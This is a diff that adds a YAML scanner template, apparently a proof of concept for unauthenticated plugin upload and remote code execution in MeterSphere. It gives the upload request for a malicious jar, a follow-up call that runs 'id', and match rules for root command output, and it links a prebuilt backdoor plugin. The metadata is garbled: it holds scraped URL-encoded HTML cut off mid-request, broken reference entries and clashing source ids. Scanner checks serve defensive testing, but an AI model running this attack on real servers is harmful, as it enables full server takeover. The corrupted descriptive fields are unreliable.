@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-19045'
+Name: 'MeterSphere 插件接口未授权访问及远程代码执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/plugin/add'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.5414.75 Safari/537.36
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryJV2KX1EL5qmKWXsd
+    PostData: |-
+      ------WebKitFormBoundaryJV2KX1EL5qmKWXsd
+      Content-Disposition: form-data; name="file"; filename="Evil.jar"
+      [Paste your jar file]
+      ------WebKitFormBoundaryJV2KX1EL5qmKWXsd--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/plugin/customMethod'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.5414.75 Safari/537.36
+      Content-Type: application/json
+    PostData: |-
+      {
+      "entry": "org.vulhub.Evil",
+      "request": "id"
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MeterSphere 插件接口未授权访问及远程代码执行
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EMeterSphere 插件接口未授权访问及远程代码执行%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EMeterSphere是基于GPLv3协议的一站式的开源持续测试平台。在其1.16.3版本及以前，插件相关管理功能未授权访问，导致攻击者可以通过上传插件的方式在服务器中执行任意代码。%3C/p%3E
+  %3Cp%3E参考连接：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://xz.aliyun.com/t/10772"%3Ehttps://xz.aliyun.com/t/10772%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E漏洞环境%3C/h2%3E
+  %3Cp%3E执行如下命令启动一个MeterSphere 1.16.3服务器：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker compose up -d
+  %3C/pre%3E
+  %3Cp%3EMeterSphere初始化成功后，访问http://your-ip:8081即可跳转到默认登录页面。%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E首先，我们访问http://your-ip:8081/plugin/list可见成功返回插件信息（虽然此时插件为空），说明/plugin/*接口存在未授权访问问题，可以利用。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602255633539.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E利用漏洞前，需要准备一个恶意MeterSphere插件。Vulhub提供了一个已经编译好的%3Ca href="https://github.com/vulhub/metersphere-plugin-Backdoor/releases/tag/v1.1.0"%3E插件%3C/a%3E以供测试（%3Cstrong%3E请勿在非授权环境下测试%3C/strong%3E）。%3C/p%3E
+  %3Cp%3E将恶意插件使用如下数据包上传：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /plugin/add HTTP/1.1
+  Host: localhost:8081
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en-US;q=0.9,en;q=0.8
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64;
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49005）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149005
+  https://xz.aliyun.com/t/10772
+  https://xz.aliyun.com/t/10772%3C/a%3E%3C/li%3E
+  http://your-ip:8081即可跳转到默认登录页面。%3C/p%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MeterSphere 插件接口未授权访问及远程代码执行
+    Description: |
+      【语料描述】MeterSphere 插件接口未授权访问及远程代码执行
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EMeterSphere 插件接口未授权访问及远程代码执行%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EMeterSphere是基于GPLv3协议的一站式的开源持续测试平台。在其1.16.3版本及以前，插件相关管理功能未授权访问，导致攻击者可以通过上传插件的方式在服务器中执行任意代码。%3C/p%3E
+      %3Cp%3E参考连接：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://xz.aliyun.com/t/10772"%3Ehttps://xz.aliyun.com/t/10772%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E漏洞环境%3C/h2%3E
+      %3Cp%3E执行如下命令启动一个MeterSphere 1.16.3服务器：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker compose up -d
+      %3C/pre%3E
+      %3Cp%3EMeterSphere初始化成功后，访问http://your-ip:8081即可跳转到默认登录页面。%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E首先，我们访问http://your-ip:8081/plugin/list可见成功返回插件信息（虽然此时插件为空），说明/plugin/*接口存在未授权访问问题，可以利用。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602255633539.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E利用漏洞前，需要准备一个恶意MeterSphere插件。Vulhub提供了一个已经编译好的%3Ca href="https://github.com/vulhub/metersphere-plugin-Backdoor/releases/tag/v1.1.0"%3E插件%3C/a%3E以供测试（%3Cstrong%3E请勿在非授权环境下测试%3C/strong%3E）。%3C/p%3E
+      %3Cp%3E将恶意插件使用如下数据包上传：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /plugin/add HTTP/1.1
+      Host: localhost:8081
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en-US;q=0.9,en;q=0.8
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64;
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49005）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49005)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49005). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
